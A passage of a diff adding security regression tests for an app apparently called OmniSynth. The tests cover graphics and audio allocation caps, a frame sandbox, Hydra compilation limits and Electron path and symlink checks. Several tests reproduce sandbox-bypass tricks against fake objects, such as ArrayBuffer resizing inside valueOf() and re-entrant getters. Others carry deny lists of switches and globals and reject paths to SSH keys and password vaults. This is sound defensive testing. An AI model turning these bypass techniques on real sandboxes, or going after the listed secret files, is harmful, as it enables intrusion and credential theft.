+        `,
+      ],
+      { encoding: "utf8", timeout: 10000 },
+    );
+    assert.equal(res.status, 0, `Frame sandbox Pass 62 test failed: ${res.stderr}`);
+    assert.equal(res.stdout.trim(), "OK");
+
+    // Verify cli/render-page/main.ts retains graphicsGuards and revokes tracked blob URLs on reset.
+    const renderPageSrc = readFileSync(resolve(process.cwd(), "cli/render-page/main.ts"), "utf8");
+    assert.match(renderPageSrc, /const graphicsGuards = installGraphicsAllocationGuards\(/);
+    assert.match(renderPageSrc, /graphicsGuards\.revokeTrackedBlobUrls\(\);/);
+    const browserSrc = readFileSync(resolve(process.cwd(), "cli/browser.ts"), "utf8");
+    assert.match(browserSrc, /DataTransferItem\.prototype, "getAsString"/);
+    assert.match(browserSrc, /TrustedTypePolicyFactory\.prototype, "createPolicy"/);
+  }
+
+  // 4. Electron: FATAL_PACKAGED_CHROMIUM_SWITCHES renderer-extension/sandbox switches,
+  //    resolveDisposableQaProfileDir symlink leaf rejection & canonicalization, and ensurePrivateDirNoFollow.
+  {
+    for (const sw of [
+      "enable-gpu-benchmarking",
+      "enable-skia-benchmarking",
+      "enable-memory-benchmarking",
+      "enable-stats-collection-bindings",
+      "origin-trial-public-key",
+      "no-zygote-sandbox",
+    ]) {
+      const found = findFatalPackagedChromiumSwitches(["OmniSynth", `--${sw}`]);
+      assert.ok(found.includes(sw), `findFatalPackagedChromiumSwitches must reject --${sw}`);
+    }
+
+    const tmpDir = mkdtempSync(join(tmpdir(), "omnisynth-pass62-qa-"));
+    try {
+      const defaultProfile = join(tmpDir, "real-default-profile");
+      const emptyTarget = join(tmpDir, "empty-qa-target");
+      const symlinkLeaf = join(tmpDir, "qa-symlink-leaf");
+      const ancestorLink = join(tmpDir, "ancestor-link");
+      mkdirSync(defaultProfile, { recursive: true });
+      mkdirSync(emptyTarget, { recursive: true });
+      symlinkSync(emptyTarget, symlinkLeaf);
+      symlinkSync(emptyTarget, ancestorLink);
+
+      // Direct symlink leaf must be rejected outright.
+      assert.equal(resolveDisposableQaProfileDir(symlinkLeaf, defaultProfile), null);
+      assert.equal(isDisposableQaProfileDir(symlinkLeaf, defaultProfile), false);
+
+      // Symlinked ancestor of a non-existent child returns the canonicalized real path so
+      // swapping the ancestor symlink afterwards cannot redirect to defaultProfile.
+      const resolvedChild = resolveDisposableQaProfileDir(join(ancestorLink, "sub"), defaultProfile);
+      assert.ok(resolvedChild, "valid disposable QA child should resolve");
+      assert.equal(resolvedChild, join(realpathSync(emptyTarget), "sub"));
+
+      // ensurePrivateDirNoFollow refuses symlinked directory without touching target permissions.
+      const permTarget = join(tmpDir, "perm-target");
+      mkdirSync(permTarget, { recursive: true });
+      chmodSync(permTarget, 0o755);
+      const permLink = join(tmpDir, "perm-link");
+      symlinkSync(permTarget, permLink);
+      assert.throws(() => ensurePrivateDirNoFollow(permLink), /Refusing symlink/i);
+      const { statSync } = await import("node:fs");
+      assert.equal(statSync(permTarget).mode & 0o777, 0o755, "symlink target permissions must remain untouched");
+
+      // Normal directory succeeds and gets mode 0o700.
+      const cleanPriv = join(tmpDir, "clean-private-dir");
+      ensurePrivateDirNoFollow(cleanPriv);
+      assert.equal(statSync(cleanPriv).mode & 0o777, 0o700);
+
+      // Verify electron/main.ts uses resolveDisposableQaProfileDir and re-verifies in app.whenReady().
+      const mainSrc = readFileSync(resolve(process.cwd(), "electron/main.ts"), "utf8");
+      assert.match(mainSrc, /resolveDisposableQaProfileDir\(rawQaUserData, protectedDefaultUserDataDirs\)/);
+      assert.match(mainSrc, /if \(qaUserData && !isDisposableQaProfileDir\(qaUserData, protectedDefaultUserDataDirs\)\)/);
+      const bridgeSrc = readFileSync(resolve(process.cwd(), "electron/bridge.ts"), "utf8");
+      assert.match(bridgeSrc, /(?:ensurePrivateDirNoFollow\(dir\)|writePrivateFileAtomicNoFollow\()/);
+      const secretsSrc = readFileSync(resolve(process.cwd(), "electron/secrets.ts"), "utf8");
+      assert.match(secretsSrc, /(?:ensurePrivateDirNoFollow\(dir\)|writePrivateFileAtomicNoFollow\()/);
+    } finally {
+      rmSync(tmpDir, { recursive: true, force: true });
+    }
+  }
+});
+
+test("Pass 63: WebGL2/ImageData RAB TOCTOU, OCULUS_multiview MSAA billing, AudioContext re-entrancy, Hydra .out() compilation caps, frame baseline attr/title reset, SharedStorage/IdleDetector/Sensor blocks, CLI FontFace.prototype seal, and Electron bridge pre-consent oracle closure", async () => {
+  // 1. WebGL2 Resizable ArrayBuffer TOCTOU in bufferData / compressedTexImage2D / compressedTexImage3D,
+  //    ImageData settings RAB TOCTOU, and OCULUS_multiview MSAA samples/numViews/VRAM billing.
+  {
+    const graphicsModUrl = pathToFileURL(resolve(process.cwd(), "shared/graphics-budget.ts")).href;
+    const script = `
+      import assert from "node:assert/strict";
+      import { installGraphicsAllocationGuards, MAX_WEBGL_BUFFER_BYTES, MAX_WEBGL_MSAA_SAMPLES } from ${JSON.stringify(graphicsModUrl)};
+
+      let lastBufUploadedBytes = 0;
+      let lastComp2dBytes = 0;
+      let lastComp3dBytes = 0;
+      const boundBufs = new Map();
+      const boundTexs = new Map();
+      let boundFbo = null;
+      const fboAttachments = new Map();
+
+      class FakeWebGL2 {
+        bindBuffer(target, buf) { boundBufs.set(target, buf); }
+        bindTexture(target, tex) { boundTexs.set(target, tex); }
+        bindFramebuffer(_target, fb) { boundFbo = fb; }
+        getParameter(pname) {
+          if (pname === 0x8894) return boundBufs.get(0x8892) ?? null; // ARRAY_BUFFER_BINDING
+          if (pname === 0x8069) return boundTexs.get(0x0de1) ?? null; // TEXTURE_BINDING_2D
+          if (pname === 0x8c1d) return boundTexs.get(0x8c1a) ?? null; // TEXTURE_BINDING_2D_ARRAY
+          if (pname === 0x8ca6 || pname === 0x8ca9) return boundFbo; // FRAMEBUFFER_BINDING
+          return null;
+        }
+        getFramebufferAttachmentParameter(_target, attachment, pname) {
+          const att = fboAttachments.get(boundFbo)?.get(attachment) ?? null;
+          if (pname === 0x8cd0) return att ? 0x1702 : 0; // FRAMEBUFFER_ATTACHMENT_OBJECT_TYPE = TEXTURE
+          if (pname === 0x8cd1) return att;
+          return null;
+        }
+        bufferData(_target, data) {
+          lastBufUploadedBytes = data?.byteLength ?? 0;
+        }
+        compressedTexImage2D(_t, _l, _if, _w, _h, _b, data) {
+          lastComp2dBytes = data?.byteLength ?? 0;
+        }
+        compressedTexImage3D(_t, _l, _if, _w, _h, _d, _b, data) {
+          lastComp3dBytes = data?.byteLength ?? 0;
+        }
+        texStorage3D() {}
+        deleteFramebuffer(fb) {
+          fboAttachments.delete(fb);
+          if (boundFbo === fb) boundFbo = null;
+        }
+        deleteTexture() {}
+        getExtension(name) {
+          if (name.toLowerCase() === "oculus_multiview") {
+            return {
+              framebufferTextureMultisampleMultiviewOVR(_target, attachment, tex) {
+                if (boundFbo) {
+                  let m = fboAttachments.get(boundFbo);
+                  if (!m) { m = new Map(); fboAttachments.set(boundFbo, m); }
+                  if (tex) m.set(attachment, tex);
+                  else m.delete(attachment);
+                }
+              },
+            };
+          }
+          return null;
+        }
+      }
+      class FakeImageData {
+        constructor(data, sw, sh, settings) {
+          this.data = data;
+          this.width = sw;
+          this.height = sh ?? Math.floor(data.length / (4 * sw));
+          this.colorSpace = settings?.colorSpace ?? "srgb";
+        }
+      }
+      globalThis.WebGL2RenderingContext = FakeWebGL2;
+      globalThis.ImageData = FakeImageData;
+
+      const { webgl: webglBudget } = installGraphicsAllocationGuards();
+      const gl = new FakeWebGL2();
+
+      // 1a. bufferData RAB resize inside srcOffset.valueOf() must be rejected before native upload.
+      const bufObj = { id: "buf1" };
+      gl.bindBuffer(0x8892, bufObj);
+      const rab1 = new ArrayBuffer(0, { maxByteLength: MAX_WEBGL_BUFFER_BYTES * 2 });
+      const view1 = new Uint8Array(rab1);
+      assert.throws(() => {
+        gl.bufferData(0x8892, view1, 0x88e4, {
+          valueOf() {
+            rab1.resize(MAX_WEBGL_BUFFER_BYTES * 2);
+            return 0;
+          },
+        });
+      }, /exceeds maximum/i);
+      assert.equal(lastBufUploadedBytes, 0, "native bufferData must not be reached after RAB resize");
+      assert.equal(webglBudget.liveBytes(), 0);
+
+      // 1b. compressedTexImage2D RAB resize inside srcOffset.valueOf() must be rejected.
+      const tex2d = { id: "tex2d" };
+      gl.bindTexture(0x0de1, tex2d);
+      const rab2 = new ArrayBuffer(0, { maxByteLength: 100 * 1024 * 1024 });
+      const view2 = new Uint8Array(rab2);
+      assert.throws(() => {
+        gl.compressedTexImage2D(0x0de1, 0, 0x9274, 4, 4, 0, view2, {
+          valueOf() {
+            rab2.resize(100 * 1024 * 1024);
+            return 0;
+          },
+        });
+      }, /exceeds per-texture limit/i);
+      assert.equal(lastComp2dBytes, 0);
+
+      // 1c. compressedTexImage3D RAB resize inside srcOffset.valueOf() must be rejected.
+      const tex3d = { id: "tex3d" };
+      gl.bindTexture(0x8c1a, tex3d);
+      const rab3 = new ArrayBuffer(0, { maxByteLength: 100 * 1024 * 1024 });
+      const view3 = new Uint8Array(rab3);
+      assert.throws(() => {
+        gl.compressedTexImage3D(0x8c1a, 0, 0x9274, 4, 4, 2, 0, view3, {
+          valueOf() {
+            rab3.resize(100 * 1024 * 1024);
+            return 0;
+          },
+        });
+      }, /exceeds per-texture limit/i);
+      assert.equal(lastComp3dBytes, 0);
+
+      // 1d. ImageData RAB resize inside settings.colorSpace getter must be rejected.
+      const rabImg = new ArrayBuffer(16, { maxByteLength: 16 * 1024 * 1024 });
+      const imgView = new Uint8ClampedArray(rabImg);
+      assert.throws(() => {
+        new globalThis.ImageData(imgView, 1, undefined, {
+          get colorSpace() {
+            rabImg.resize(16 * 1024 * 1024);
+            return "srgb";
+          },
+        });
+      }, /height must not exceed/i);
+
+      // 1e. OCULUS_multiview framebufferTextureMultisampleMultiviewOVR caps samples & bills implicit MSAA VRAM.
+      const mvTex = { id: "mvTex" };
+      const fb = { id: "fb1" };
+      gl.bindTexture(0x8c1a, mvTex);
+      gl.texStorage3D(0x8c1a, 1, 0x8058 /* RGBA8 */, 1024, 1024, 2); // 8 MiB
+      gl.bindFramebuffer(0x8d40, fb);
+      const mvExt = gl.getExtension("OCULUS_multiview");
+      assert.throws(() => {
+        mvExt.framebufferTextureMultisampleMultiviewOVR(0x8d40, 0x8ce0, mvTex, 0, MAX_WEBGL_MSAA_SAMPLES + 1, 0, 2);
+      }, /exceeds safety limits/i);
+      const beforeMv = webglBudget.liveBytes();
+      assert.equal(beforeMv, 8 * 1024 * 1024);
+      mvExt.framebufferTextureMultisampleMultiviewOVR(0x8d40, 0x8ce0, mvTex, 0, 4, 0, 2);
+      assert.equal(webglBudget.liveBytes(), 8 * 1024 * 1024 + 32 * 1024 * 1024, "implicit 4x MSAA VRAM must be billed");
+      gl.deleteFramebuffer(fb);
+      assert.equal(webglBudget.liveBytes(), 8 * 1024 * 1024, "deleting FBO must release implicit MSAA VRAM");
+      console.log("OK");
+    `;
+    const res = spawnSync(process.execPath, ["--input-type=module", "-e", script], {
+      encoding: "utf8",
+      timeout: 15000,
+    });
+    assert.equal(res.status, 0, `Pass 63 graphics RAB/multiview test failed: ${res.stderr}`);
+    assert.equal(res.stdout.trim(), "OK");
+  }
+
+  // 2. Re-entrant AudioContext and OfflineAudioContext option getter / valueOf() cap enforcement.
+  {
+    const audioModUrl = pathToFileURL(resolve(process.cwd(), "shared/audio-budget.ts")).href;
+    const script = `
+      import assert from "node:assert/strict";
+      import { installAudioAllocationGuards } from ${JSON.stringify(audioModUrl)};
+
+      class FakeAudioContext {
+        constructor(opts) { this.opts = opts; }
+        close() { return Promise.resolve(); }
+      }
+      class FakeOfflineAudioContext {
+        constructor(...args) { this.args = args; }
+        startRendering() { return Promise.resolve({}); }
+      }
+      globalThis.AudioContext = FakeAudioContext;
+      globalThis.OfflineAudioContext = FakeOfflineAudioContext;
+
+      installAudioAllocationGuards({ maxLiveAudioContexts: 4, maxLiveOfflineAudioContexts: 6 });
+
+      const liveAc = [];
+      let acDepth = 0;
+      let acRejected = false;
+      function spawnAc() {
+        if (acDepth >= 12) return;
+        acDepth++;
+        try {
+          const c = new globalThis.AudioContext({
+            get sampleRate() {
+              spawnAc();
+              return 48000;
+            },
+          });
+          liveAc.push(c);
+        } catch (err) {
+          if (/Active AudioContext limit exceeded/i.test(String(err))) acRejected = true;
+        }
+      }
+      spawnAc();
+      assert.equal(acRejected, true, "re-entrant AudioContext getter must hit cap");
+      assert.equal(liveAc.length, 4, "must never construct more than maxLiveAudioContexts=4");
+
+      const liveOac = [];
+      let oacDepth = 0;
+      let oacRejected = false;
+      function spawnOac() {
+        if (oacDepth >= 16) return;
+        oacDepth++;
+        try {
+          const c = new globalThis.OfflineAudioContext(1, {
+            valueOf() {
+              spawnOac();
+              return 128;
+            },
+          }, 48000);
+          liveOac.push(c);
+        } catch (err) {
+          if (/Active OfflineAudioContext limit exceeded/i.test(String(err))) oacRejected = true;
+        }
+      }
+      spawnOac();
+      assert.equal(oacRejected, true, "re-entrant OfflineAudioContext valueOf must hit cap");
+      assert.equal(liveOac.length, 6, "must never construct more than maxLiveOfflineAudioContexts=6");
+      console.log("OK");
+    `;
+    const res = spawnSync(process.execPath, ["--input-type=module", "-e", script], {
+      encoding: "utf8",
+      timeout: 15000,
+    });
+    assert.equal(res.status, 0, `Pass 63 audio context re-entrancy test failed: ${res.stderr}`);
+    assert.equal(res.stdout.trim(), "OK");
+  }
+
+  // 3. Frame sandbox: SharedStorage/IdleDetector/Generic Sensors blocked + sealed, resetEpoch restores
+  //    document.title, window.status, and baseline element attributes; cli/browser.ts seals FontFace.prototype.
+  {
+    const frameModUrl = pathToFileURL(resolve(process.cwd(), "shared/frame-sandbox.ts")).href;
+    const script = `
+      import assert from "node:assert/strict";
+      import {
+        DEFAULT_BLOCKED_GLOBALS,
+        installScopedEventListeners,
+        installUntrustedFrameSandbox,
+      } from ${JSON.stringify(frameModUrl)};
+
+      for (const name of [
+        "sharedStorage",
+        "SharedStorage",
+        "SharedStorageWorklet",
+        "IdleDetector",
+        "Sensor",
+        "Accelerometer",
+        "Gyroscope",
+        "Magnetometer",
+        "AmbientLightSensor",
+      ]) {
+        assert.ok(DEFAULT_BLOCKED_GLOBALS.includes(name), name + " must be in DEFAULT_BLOCKED_GLOBALS");
+      }
+
+      class FakeSharedStorage { set() { return Promise.resolve(); } }
+      class FakeIdleDetector { start() { return Promise.resolve(); } }
+      const ssProto = FakeSharedStorage.prototype;
+      const idleProto = FakeIdleDetector.prototype;
+      globalThis.SharedStorage = FakeSharedStorage;
+      globalThis.sharedStorage = new FakeSharedStorage();
+      globalThis.IdleDetector = FakeIdleDetector;
+
+      // Let Node 22's lazy undici llhttp WebAssembly initialization settle before
+      // installUntrustedFrameSandbox() deletes globalThis.WebAssembly.
+      if (typeof fetch === "function") {
+        try { await fetch("http://127.0.0.1:1", { signal: AbortSignal.timeout(50) }); } catch {}
+      }
+      await new Promise((r) => setTimeout(r, 50));
+
+      installUntrustedFrameSandbox({ label: "test-pass63" });
+      assert.equal(globalThis.SharedStorage, undefined);
+      assert.equal(globalThis.sharedStorage, undefined);
+      assert.equal(globalThis.IdleDetector, undefined);
+      assert.equal(Object.isExtensible(ssProto), false, "SharedStorage.prototype must be sealed");
+      assert.equal(ssProto.constructor, undefined, "SharedStorage.prototype.constructor must be scrubbed");
+      assert.throws(() => ssProto.set(), /disabled/i);
+      assert.equal(Object.isExtensible(idleProto), false, "IdleDetector.prototype must be sealed");
+      assert.throws(() => idleProto.start(), /disabled/i);
+
+      // Fake baseline DOM for resetEpoch title + attribute restoration verification.
+      const makeEl = (initialAttrs) => {
+        const map = new Map(Object.entries(initialAttrs));
+        return {
+          get attributes() {
+            return Array.from(map.entries()).map(([name, value]) => ({ namespaceURI: null, name, localName: name, value }));
+          },
+          setAttribute(n, v) { map.set(n, String(v)); },
+          removeAttribute(n) { map.delete(n); },
+          getAttribute(n) { return map.has(n) ? map.get(n) : null; },
+          firstChild: null,
+          nextSibling: null,
+        };
+      };
+      const fakeHtml = makeEl({ lang: "en" });
+      const fakeHead = makeEl({});
+      const fakeBody = makeEl({});
+      const fakeDoc = {
+        title: "OmniSynth Baseline",
+        documentElement: fakeHtml,
+        head: fakeHead,
+        body: fakeBody,
+      };
+      const fakeWin = {
+        status: "",
+        document: fakeDoc,
+        addEventListener() {},
+        removeEventListener() {},
+      };
+      const scoped = installScopedEventListeners({ target: fakeWin, pruneAddedDomNodes: true });
+      scoped.activate();
+      fakeDoc.title = "EPOCH1_SECRET";
+      fakeWin.status = "EPOCH1_STATUS";
+      fakeHtml.setAttribute("style", "--leak: 1");
+      fakeHtml.removeAttribute("lang");
+      fakeBody.setAttribute("data-leak", "PAYLOAD");
+
+      scoped.resetEpoch();
+      assert.equal(fakeDoc.title, "OmniSynth Baseline", "document.title must be restored on resetEpoch");
+      assert.equal(fakeHtml.getAttribute("lang"), "en", "removed baseline attr must be restored");
+      assert.equal(fakeHtml.getAttribute("style"), null, "added inline style attr must be removed");
+      assert.equal(fakeBody.getAttribute("data-leak"), null, "added data-* attr must be removed");
+      console.log("OK");
+    `;
+    const res = spawnSync(process.execPath, ["--input-type=module", "-e", script], {
+      encoding: "utf8",
+      timeout: 15000,
+    });
+    assert.equal(res.status, 0, `Pass 63 frame sandbox test failed: ${res.stderr}`);
+    assert.equal(res.stdout.trim(), "OK");
+
+    const browserSrc = readFileSync(resolve(process.cwd(), "cli/browser.ts"), "utf8");
+    assert.match(browserSrc, /FontFace\.prototype, "load"/);
+    assert.match(browserSrc, /FontFace\.prototype, "loaded"/);
+    assert.match(browserSrc, /_sealBlockedProto\(FontFace\.prototype\)/);
+    assert.match(browserSrc, /_sealBlockedProto\(DataTransferItem\.prototype\)/);
+  }
+
+  // 4. Hydra .out() per-frame ban, per-sketch & cumulative compilation caps, and persistent fn seals.
+  {
+    const {
+      hardenHydraRuntime,
+      MAX_HYDRA_OUT_COMPILATIONS_PER_SKETCH,
+      MAX_HYDRA_TOTAL_OUT_COMPILATIONS,
+    } = await import("../../hydra/hardening.ts");
+    class FakeOutput {
+      id: string;
+      draw = () => {};
+      constructor(id: string) { this.id = id; }
+      render(_passes?: unknown) {}
+      tick() {}
+      getCurrent() { return {}; }
+      getTexture() { return {}; }
+    }
+    class FakeSource {
+      clear() {}
+      tick() {}
+      getTexture() { return {}; }
+    }
+    class FakeBaseGlslSource {
+      defaultOutput: FakeOutput;
+      transforms: unknown[] = [];
+      type = "src";
+      constructor(out: FakeOutput) { this.defaultOutput = out; }
+      glsl() { return [{ frag: "void main() { gl_FragColor = vec4(1.0); }", uniforms: {} }]; }
+      out(o: FakeOutput) { o.render(this.glsl()); }
+    }
+    class FakeGlslSource extends FakeBaseGlslSource {}
+    const o0 = new FakeOutput("o0");
+    const o1 = new FakeOutput("o1");
+    const o2 = new FakeOutput("o2");
+    const o3 = new FakeOutput("o3");
+    const s0 = new FakeSource();
+    const s1 = new FakeSource();
+    const s2 = new FakeSource();
+    const s3 = new FakeSource();
+    const gen = {
+      sourceClass: FakeGlslSource as new (out: FakeOutput) => FakeGlslSource,
+      glslTransforms: {},
+      generators: {} as Record<string, unknown>,
+      setFunction: () => {},
+      _addMethod: () => {},
+      init: () => {},
+    };
+    const synth: Record<string, unknown> = {
+      o0, o1, o2, o3, s0, s1, s2, s3,
+      o: [o0, o1, o2, o3],
+      s: [s0, s1, s2, s3],
+      solid: () => new gen.sourceClass(o0),
+      osc: () => new gen.sourceClass(o0),
+      render: () => {},
+      hush: () => {},
+    };
+    gen.generators = { osc: synth.osc, solid: synth.solid };
+    const hydra: Record<string, unknown> = {
+      synth,
+      o: [o0, o1, o2, o3],
+      s: [s0, s1, s2, s3],
+      generator: gen,
+      tick() { (synth.update as (() => void) | undefined)?.(); },
+    };
+    const { resetSketch, tickFrame, needsFrameReset } = hardenHydraRuntime(hydra, synth);
+
+    // Persistent methods must be non-extensible.
+    assert.equal(Object.isExtensible(FakeGlslSource.prototype.out), false);
+    assert.equal(Object.isExtensible(o0.render), false);
+    assert.equal(Object.isExtensible(s0.clear), false);
+
+    // Calling .out() inside tickFrame() per-frame callback must throw.
+    let perFrameErr = "";
+    synth.update = () => {
+      try {
+        (synth.osc as () => FakeGlslSource)().out(o1);
+      } catch (err) {
+        perFrameErr = String(err);
+      }
+    };
+    tickFrame(16);
+    synth.update = () => {};
+    assert.match(perFrameErr, /cannot be called inside per-frame render callbacks/i);
+
+    // Per-sketch cap: 32 succeed, 33rd throws; resetSketch() resets per-sketch counter without charging solid() blanking.
+    for (let i = 0; i < MAX_HYDRA_OUT_COMPILATIONS_PER_SKETCH; i++) {
+      (synth.osc as () => FakeGlslSource)().out(o0);
+    }
+    assert.throws(() => (synth.osc as () => FakeGlslSource)().out(o0), /exceeded maximum 32/i);
+    assert.equal(needsFrameReset(), false);
+
+    // Exhaust cumulative cap across sketches; resetSketch() blanking must not interfere, and needsFrameReset() becomes true.
+    const sketchesNeeded = Math.floor(MAX_HYDRA_TOTAL_OUT_COMPILATIONS / MAX_HYDRA_OUT_COMPILATIONS_PER_SKETCH);
+    for (let s = 1; s < sketchesNeeded; s++) {
+      resetSketch();
+      for (let i = 0; i < MAX_HYDRA_OUT_COMPILATIONS_PER_SKETCH; i++) {
+        (synth.osc as () => FakeGlslSource)().out(o0);
+      }
+    }
+    assert.equal(needsFrameReset(), true, "reaching MAX_HYDRA_TOTAL_OUT_COMPILATIONS must set needsFrameReset()");
+    resetSketch();
+    assert.throws(() => (synth.osc as () => FakeGlslSource)().out(o0), /cumulative shader compilations/i);
+
+    const hydraCanvasSrc = readFileSync(resolve(process.cwd(), "src/components/HydraCanvas.tsx"), "utf8");
+    assert.match(hydraCanvasSrc, /onResetRequired/);
+    const strudelMainSrc = readFileSync(resolve(process.cwd(), "strudel/main.ts"), "utf8");
+    assert.match(strudelMainSrc, /value instanceof PatternSafetyError && evalInFlight > 0/);
+    const strudelEngineSrc = readFileSync(resolve(process.cwd(), "src/engine/strudel.ts"), "utf8");
+    assert.match(strudelEngineSrc, /data\.resetRequired === true && call\.operation === revision/);
+  }
+
+  // 5. Electron Bridge pre-consent pure-lexical validation (zero filesystem/TCC oracle),
+  //    post-consent symlink-identity check, MCP window-readiness check, and bundled CLI DNS switches.
+  {
+    const home = "/Users/alice";
+    let touchedUserPath = false;
+    const opts = {
+      home,
+      resolveReal: (p: string) => {
+        if (p.includes("probe_doc")) touchedUserPath = true;
+        return p;
+      },
+    };
+    // Both existing and nonexistent supported files under ~/Documents pass lexically with ZERO fs calls.
+    const okLex = validateBridgeAttachmentPathLexical(`${home}/Documents/probe_doc.txt`, opts);
+    assert.equal(okLex.ok, true);
+    assert.equal(touchedUserPath, false, "pre-consent lexical validation must never call realpathSync on user paths");
+
+    // Unsupported extensions (.pdf, .kdbx, .sqlite) are rejected lexically before consent.
+    assert.equal(validateBridgeAttachmentPathLexical(`${home}/Documents/taxes.pdf`, opts).ok, false);
+    assert.equal(validateBridgeAttachmentPathLexical(`${home}/Documents/vault.kdbx`, opts).ok, false);
+    assert.equal(validateBridgeAttachmentPathLexical(`${home}/.ssh/id_rsa.txt`, opts).ok, false);
+    assert.equal(touchedUserPath, false);
+
+    // isSameConsentedAttachmentPath permits macOS /tmp & /var root symlinks and rejects user symlink redirection.
+    assert.equal(isSameConsentedAttachmentPath("/tmp/a.txt", "/private/tmp/a.txt", "darwin"), true);
+    assert.equal(isSameConsentedAttachmentPath("/var/folders/x/a.wav", "/private/var/folders/x/a.wav", "darwin"), true);
+    assert.equal(isSameConsentedAttachmentPath("/Users/alice/link.txt", "/Users/alice/secret.txt", "darwin"), false);
+    assert.equal(isSameConsentedAttachmentPath("/tmp/a.txt", "/private/tmp/a.txt", "linux"), false);
+
+    const bridgeSrc = readFileSync(resolve(process.cwd(), "electron/bridge.ts"), "utf8");
+    assert.match(bridgeSrc, /validateBridgeAttachmentPathLexical\(p, policyOpts\)/);
+    assert.match(bridgeSrc, /isSameConsentedAttachmentPath\(lexicalPath, check\.realPath\)/);
+    assert.match(bridgeSrc, /if \(name === "omnisynth_generate"\)[\s\S]{0,600}!win \|\| win\.isDestroyed\(\) \|\| win\.webContents\.isLoading\(\)/);
+
+    const mainSrc = readFileSync(resolve(process.cwd(), "electron/main.ts"), "utf8");
+    assert.match(mainSrc, /appendSwitch\("dns-prefetch-disable"\)/);
+    assert.match(mainSrc, /appendSwitch\("disable-background-networking"\)/);
+    assert.match(mainSrc, /appendSwitch\("host-resolver-rules", "MAP \* ~NOTFOUND, EXCLUDE 127\.0\.0\.1"\)/);
+  }
+});
+
+test("Pass 64: OCULUS_multiview MSAA error/resize/samples=1 bypasses, CappedImageData newTarget.prototype RAB TOCTOU, <meta>/<base> CSP/refresh lockdown, global define writable:false lock-in, and Electron private dir/file symlink & external URL normalization", async () => {
+  // 1. OCULUS_multiview (3 vectors) + CappedImageData newTarget.prototype RAB TOCTOU.
+  {
+    const graphicsModUrl = pathToFileURL(resolve(process.cwd(), "shared/graphics-budget.ts")).href;
+    const script = `
+      import assert from "node:assert/strict";
+      import { installGraphicsAllocationGuards, MAX_WEBGL_SINGLE_ALLOC_BYTES } from ${JSON.stringify(graphicsModUrl)};
+
+      const boundTexs = new Map();
+      let boundFbo = null;
+      const fboAttachments = new Map();
+      const fboSamples = new Map();
+      let forceReportedSamples = 0;
+
+      class FakeWebGL2 {
+        bindTexture(target, tex) { boundTexs.set(target, tex); }
+        bindFramebuffer(_target, fb) { boundFbo = fb; }
+        getParameter(pname) {
+          if (pname === 0x8c1d) return boundTexs.get(0x8c1a) ?? null;
+          if (pname === 0x8ca6 || pname === 0x8ca9) return boundFbo;
+          return null;
+        }
+        getFramebufferAttachmentParameter(_target, attachment, pname) {
+          const att = fboAttachments.get(boundFbo)?.get(attachment) ?? null;
+          if (pname === 0x8cd0) return att ? 0x1702 : 0;
+          if (pname === 0x8cd1) return att;
+          if (pname === 0x8d6c) return (att && forceReportedSamples > 0) ? forceReportedSamples : (fboSamples.get(boundFbo)?.get(attachment) ?? 0);
+          return null;
+        }
+        texStorage3D() {}
+        framebufferTexture2D(_target, attachment, _texTarget, tex, level) {
+          // Simulate GL_INVALID_VALUE on invalid mip level: existing attachment & MSAA stay intact.
+          if (level > 10) return;
+          if (boundFbo) {
+            let m = fboAttachments.get(boundFbo);
+            if (!m) { m = new Map(); fboAttachments.set(boundFbo, m); }
+            let sm = fboSamples.get(boundFbo);
+            if (!sm) { sm = new Map(); fboSamples.set(boundFbo, sm); }
+            if (tex) { m.set(attachment, tex); sm.set(attachment, 0); }
+            else { m.delete(attachment); sm.delete(attachment); }
+          }
+        }
+        deleteFramebuffer(fb) {
+          fboAttachments.delete(fb);
+          fboSamples.delete(fb);
+          if (boundFbo === fb) boundFbo = null;
+        }
+        deleteTexture() {}
+        getExtension(name) {
+          if (name.toLowerCase() === "oculus_multiview") {
+            return {
+              framebufferTextureMultisampleMultiviewOVR(_target, attachment, tex, level, samples) {
+                if (level > 10) return; // Silent GL_INVALID_VALUE no-op
+                if (boundFbo) {
+                  let m = fboAttachments.get(boundFbo);
+                  if (!m) { m = new Map(); fboAttachments.set(boundFbo, m); }
+                  let sm = fboSamples.get(boundFbo);
+                  if (!sm) { sm = new Map(); fboSamples.set(boundFbo, sm); }
+                  if (tex) {
+                    m.set(attachment, tex);
+                    sm.set(attachment, samples >= 1 ? Math.max(samples, 4) : 0);
+                  } else {
+                    m.delete(attachment);
+                    sm.delete(attachment);
+                  }
+                }
+              },
+            };
+          }
+          return null;
+        }
+      }
+      class FakeImageData {
+        constructor(data, sw, sh) {
+          this.data = data;
+          this.width = sw;
+          this.height = sh ?? Math.floor(data.length / (4 * sw));
+        }
+      }
+      globalThis.WebGL2RenderingContext = FakeWebGL2;
+      globalThis.ImageData = FakeImageData;
+
+      const { webgl: webglBudget, graphics: graphicsBudget } = installGraphicsAllocationGuards();
+      const gl = new globalThis.WebGL2RenderingContext();
+      const mvExt = gl.getExtension("OCULUS_multiview");
+
+      // 1a. Silent GL errors in framebufferTexture2D / framebufferTextureMultisampleMultiviewOVR
+      //     must NOT prematurely release live fbo:msaa:* retainers.
+      const t1 = { id: "t1" };
+      const fb1 = { id: "fb1" };
+      gl.bindTexture(0x8c1a, t1);
+      gl.texStorage3D(0x8c1a, 1, 0x8058 /* RGBA8 */, 1024, 1024, 2); // 8 MiB
+      gl.bindFramebuffer(0x8d40, fb1);
+      mvExt.framebufferTextureMultisampleMultiviewOVR(0x8d40, 0x8ce0, t1, 0, 4, 0, 2);
+      assert.equal(webglBudget.liveBytes(), 8 * 1024 * 1024 + 32 * 1024 * 1024);
+      gl.framebufferTexture2D(0x8d40, 0x8ce0, 0x0de1, t1, 999);
+      assert.equal(webglBudget.liveBytes(), 8 * 1024 * 1024 + 32 * 1024 * 1024, "silent GL error in framebufferTexture2D must not clear MSAA retainer");
+      mvExt.framebufferTextureMultisampleMultiviewOVR(0x8d40, 0x8ce0, t1, 999, 0, 0, 2);
+      assert.equal(webglBudget.liveBytes(), 8 * 1024 * 1024 + 32 * 1024 * 1024, "silent GL error in multiview samples=0 must not clear MSAA retainer");
+      // Genuine non-MSAA replacement (level=0, samples=0) DOES release the MSAA retainer.
+      gl.framebufferTexture2D(0x8d40, 0x8ce0, 0x0de1, t1, 0);
+      assert.equal(webglBudget.liveBytes(), 8 * 1024 * 1024, "valid non-MSAA replacement must release MSAA retainer");
+      gl.deleteFramebuffer(fb1);
+
+      // 1b. Attach-before-allocate: attaching a 0-byte texture with 8x MSAA and then allocating
+      //     must bill & cap the implicit MSAA VRAM (and reject > MAX_WEBGL_SINGLE_ALLOC_BYTES).
+      const t2 = { id: "t2" };
+      const fb2 = { id: "fb2" };
